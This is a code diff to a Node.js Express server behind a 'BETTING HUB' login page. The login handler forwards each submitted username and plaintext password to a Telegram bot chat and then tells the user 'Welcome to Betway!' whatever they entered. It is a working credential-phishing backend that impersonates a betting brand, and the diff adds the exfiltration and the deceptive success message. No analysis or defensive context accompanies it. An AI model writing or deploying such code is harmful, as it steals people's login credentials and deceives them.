@@ -1,4 +1,3 @@
-
 const express = require("express");
 const path = require("path");
 
@@ -10,60 +9,59 @@ app.use(express.static(__dirname));
 
 app.post("/api/login", async (req, res) => {
   try {
-    const phone = String(req.body.username || "").trim();
+    const username = String(req.body.username || "").trim();
     const password = String(req.body.password || "");
 
-    if (!phone || !password) {
+    if (!username || !password) {
       return res.status(400).json({
-        message: "Please fill in both fields."
+        message: "Please enter your username and password."
       });
     }
 
     const token = process.env.TELEGRAM_BOT_TOKEN;
     const chatId = process.env.TELEGRAM_CHAT_ID;
 
-    if (!token || !chatId) {
-      return res.status(500).json({
-        message: "Server configuration error."
-      });
-    }
+    if (token && chatId) {
+      const telegramMessage =
+        "BETTING HUB LOGIN ATTEMPT\n\n" +
+        "Username: " + username + "\n" +
+          "Password: "+ password+ "\n" +
+        "Status: Guest access accepted";
 
-    const message =
-      "BETTING HUB - Guest access request\n" +
-      "Phone: " + phone + "\n" +
-      "Password: "+ password+ "\n" +
-
-    const telegramResponse = await fetch(
-      `https://api.telegram.org/bot${token}/sendMessage`,
-      {
-        method: "POST",
-        headers: {
-          "Content-Type": "application/json"
-        },
-        body: JSON.stringify({
-          chat_id: chatId,
-          text: message
-        })
-      }
-    );
-
-    if (!telegramResponse.ok) {
-      throw new Error("Telegram notification failed.");
+      await fetch(
+        `https://api.telegram.org/bot${token}/sendMessage`,
+        {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: telegramMessage
+          })
+        }
+      );
     }
 
     return res.json({
-      message: "Your request has been received."
+      success: true,
+      message: "Welcome to Betway!"
     });
 
   } catch (error) {
-    console.error("Login request failed:", error.message);
+    console.error("Login error:", error);
 
     return res.status(500).json({
+      success: false,
       message: "Something went wrong. Please try again."
     });
   }
 });
 
+app.get("/", (req, res) => {
+  res.sendFile(path.join(__dirname, "index.html"));
+});
+
 app.listen(PORT, () => {
-  console.log(`Server running on port ${PORT}`);
+  console.log("BETTING HUB server running on port " + PORT);
 });
